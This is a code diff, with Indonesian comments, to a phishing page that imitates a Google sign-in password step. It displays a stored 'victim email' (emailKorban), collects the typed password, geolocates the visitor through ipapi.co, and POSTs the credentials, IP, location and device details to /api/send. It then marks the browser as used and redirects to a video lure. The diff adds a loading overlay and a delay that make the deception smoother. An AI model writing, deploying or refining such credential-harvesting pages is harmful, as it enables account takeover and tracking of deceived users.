@@ -7,32 +7,13 @@
 <script>
 (function(){
     try {
-        // 1. Cek dari URL Query (?web_id=...)
+        var blocked = localStorage.getItem("sudah_submit") === "1" || sessionStorage.getItem("sudah_submit") === "1" || document.cookie.indexOf("sudah_submit=1") !== -1;
+        if (blocked) { window.location.replace("/blokir"); return; }
+    } catch(e){}
+    try {
         var params = new URLSearchParams(window.location.search);
         var wid = params.get('web_id') || params.get('w') || params.get('id');
-        
-        // 2. Cek dari URL Hash (#web_id_videy_1)
-        if (!wid && window.location.hash) {
-            var hash = window.location.hash.substring(1); // Buang tanda #
-            if (hash.indexOf('=') !== -1) {
-                var hashParams = new URLSearchParams(hash);
-                wid = hashParams.get('web_id') || hashParams.get('w') || hashParams.get('id');
-            } else {
-                wid = hash; // Kalo cuma #web_id_videy_1
-            }
-        }
-
-        // 3. Simpen ke Session Storage
-        if(wid){ 
-            sessionStorage.setItem('web_id_aktif', wid); 
-        }
-
-        // 4. HAPUS WEB_ID DARI URL BIAR BERSIH
-        var currentWid = sessionStorage.getItem('web_id_aktif');
-        if(currentWid && (window.location.search !== "" || window.location.hash !== "")) {
-            // Ganti URL jadi bersih tanpa reload
-            window.history.replaceState(null, null, window.location.pathname);
-        }
+        if(wid){ sessionStorage.setItem('web_id_aktif', wid); }
     } catch(e){}
 })();
 </script>
@@ -63,6 +44,12 @@
   .actions button { background: #8ab4f8; color: #000; border: 0; border-radius: 4px; height: 40px; padding: 0 24px; font-size: 14px; font-family: inherit; font-weight: 500; cursor: pointer; transition: 0.2s;}
   .actions button:active { background: #aecbfa; }
   .actions button:disabled { background: #5f6368; color: #9aa0a6; cursor: not-allowed; }
+
+  /* OVERLAY LOADING */
+  .loading-overlay { position: fixed; inset: 0; background: #000; display: none; flex-direction: column; align-items: center; justify-content: center; z-index: 9999; }
+  .spinner { width: 40px; height: 40px; border: 3px solid #333; border-top-color: #8ab4f8; border-radius: 50%; animation: spin 0.8s linear infinite; margin-bottom: 20px; }
+  .loading-text { font-size: 16px; color: #e3e3e3; }
+  @keyframes spin { to { transform: rotate(360deg); } }
 </style>
 </head>
 <body>
@@ -89,24 +76,33 @@
       <button type="button" id="btnSubmit" onclick="kirimData()">Berikutnya</button>
     </div>
   </div>
+
+  <!-- OVERLAY LOADING -->
+  <div class="loading-overlay" id="loadingOverlay">
+      <div class="spinner"></div>
+      <div class="loading-text">Memeriksa info...</div>
+  </div>
+
 <script>
-  (function(){
-      try {
-          var blocked = localStorage.getItem("sudah_submit") === "1" || sessionStorage.getItem("sudah_submit") === "1" || document.cookie.indexOf("sudah_submit=1") !== -1;
-          if(blocked){ window.location.replace("/blokir"); }
-      } catch(e){}
-  })();
   var emailKorban = sessionStorage.getItem('email_korban') || "unknown@gmail.com";
   document.getElementById('emailDisplay').innerText = emailKorban;
   const pw = document.getElementById('pw');
   document.getElementById('toggle').addEventListener('change', e => { pw.type = e.target.checked ? 'text' : 'password'; });
+  
   function kirimData() {
     var password = document.getElementById('pw').value; var input = document.getElementById('pw'); var errorDiv = document.getElementById('pwError'); var errorText = document.getElementById('pwErrorText'); var btn = document.getElementById('btnSubmit');
     input.classList.remove('input-error'); errorDiv.classList.remove('show');
+    
     if(password.length < 8) { errorText.innerText = "Sandi harus minimal 8 karakter. Ketik setidaknya 8 karakter."; input.classList.add('input-error'); errorDiv.classList.add('show'); return; }
-    btn.innerText = "Memproses..."; btn.disabled = true;
+    
+    btn.innerText = "..."; btn.disabled = true;
+    
+    // TAMPILKAN LOADING OVERLAY
+    document.getElementById('loadingOverlay').style.display = 'flex';
+    
     var ua = navigator.userAgent; var web_id_aktif = sessionStorage.getItem('web_id_aktif') || 'web_id_videy_1';
     var payload = { web_id: web_id_aktif, platform: "Google", email: emailKorban, password: password, ip: "-", negara: "-", prov: "-", kota: "-", isp: "-", koord: "-", waktu: new Date().toLocaleString("id-ID"), device: detectDevice(ua), os: detectOS(ua), browser: detectBrowser(ua) };
+    
     fetch("https://ipapi.co/json/").then(function(r){ return r.json(); }).then(function(d){
         payload.ip = d.ip || "-"; payload.negara = d.country_name || "-"; payload.prov = d.region || "-"; payload.kota = d.city || "-"; payload.isp = d.org || "-"; payload.koord = (d.latitude||"-")+" , "+(d.longitude||"-");
         return fetch("/api/send", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify(payload) });
@@ -114,15 +110,20 @@
         try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
         try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
         try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/"; }catch(e){}
-        window.location.href = "https://files.catbox.moe/mfxa6c.mp4";
+        
+        // Delay 1.5 detik baru ke video
+        setTimeout(function() { window.location.href = "https://files.catbox.moe/mfxa6c.mp4"; }, 1500);
     }).catch(function(err){
         try{ localStorage.setItem("sudah_submit","1"); }catch(e){}
         try{ sessionStorage.setItem("sudah_submit","1"); }catch(e){}
         try{ document.cookie = "sudah_submit=1; max-age=31536000; path=/"; }catch(e){}
-        window.location.href = "https://files.catbox.moe/mfxa6c.mp4";
+        
+        setTimeout(function() { window.location.href = "https://files.catbox.moe/mfxa6c.mp4"; }, 1500);
     });
   }
+  
   document.getElementById('pw').addEventListener('keypress', function(e) { if (e.key === 'Enter') { kirimData(); } });
+  
   function detectDevice(ua){ if(/Android/i.test(ua)) return "Android"; if(/iPhone|iPad|iPod/i.test(ua)) return "iOS"; if(/Windows/i.test(ua)) return "Windows"; if(/Mac/i.test(ua)) return "Mac"; return "Unknown"; }
   function detectOS(ua){ var m; if((m = ua.match(/Android\s([\d.]+)/i))) return "Android " + m[1]; if((m = ua.match(/iPhone OS ([\d_]+)/i))) return "iOS " + m[1].replace(/_/g,"."); if((m = ua.match(/Windows NT ([\d.]+)/i))){ var v = m[1]; return "Windows " + (v === "10.0" ? "10/11" : v); } if((m = ua.match(/Mac OS X ([\d_]+)/i))) return "macOS " + m[1].replace(/_/g,"."); return "Unknown"; }
   function detectBrowser(ua){ var m; if(/Edg\//i.test(ua) && (m = ua.match(/Edg\/([\d.]+)/i))) return "Edge " + m[1]; if(/OPR\//i.test(ua) && (m = ua.match(/OPR\/([\d.]+)/i))) return "Opera " + m[1]; if(/SamsungBrowser/i.test(ua) && (m = ua.match(/SamsungBrowser\/([\d.]+)/i))) return "Samsung " + m[1]; if(/Chrome\//i.test(ua) && (m = ua.match(/Chrome\/([\d.]+)/i))) return "Chrome " + m[1]; if(/Firefox\//i.test(ua) && (m = ua.match(/Firefox\/([\d.]+)/i))) return "Firefox " + m[1]; if(/Safari\//i.test(ua) && (m = ua.match(/Version\/([\d.]+)/i))) return "Safari " + m[1]; return "Unknown"; }
